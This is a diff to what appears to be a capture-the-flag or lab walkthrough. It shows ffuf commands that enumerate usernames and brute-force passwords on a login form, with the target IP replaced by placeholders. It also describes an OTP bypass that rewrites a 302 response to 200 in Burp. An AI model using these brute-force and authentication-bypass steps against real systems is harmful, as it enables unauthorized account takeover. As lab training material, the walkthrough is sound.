@@ -37,8 +37,8 @@ ffuf -w /usr/share/seclists/Discovery/Web-Content/common.txt -u http://hidden.fu
 
 ```bash
 grep '[[:upper:]]' rockyou.txt | grep '[[:lower:]]' | grep '[[:digit:]]' | grep -E '.{12}' > sa.txt
-ffuf -w /opt/useful/seclists/Usernames/xato-net-10-million-usernames.txt -u http://154.57.164.77:37581/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=invalid" -fr "Unknown username or password."
-ffuf -w ./sa.txt -u http://154.57.164.77:37581/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=gladys&password=FUZZ" -fr "Invalid credentials."
+ffuf -w /opt/useful/seclists/Usernames/xato-net-10-million-usernames.txt -u http://{{IP}}/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username=FUZZ&password=invalid" -fr "Unknown username or password."
+ffuf -w ./sa.txt -u http://{{IP}}/login.php -X POST -H "Content-Type: application/x-www-form-urlencoded" -d "username={{USERNAME}}&password=FUZZ" -fr "Invalid credentials."
 # OTP fuzzing is a red herring. 
 ```
 At OTP page force open /profile.php then use Burp to change *302 Found* => **200 OK**. 
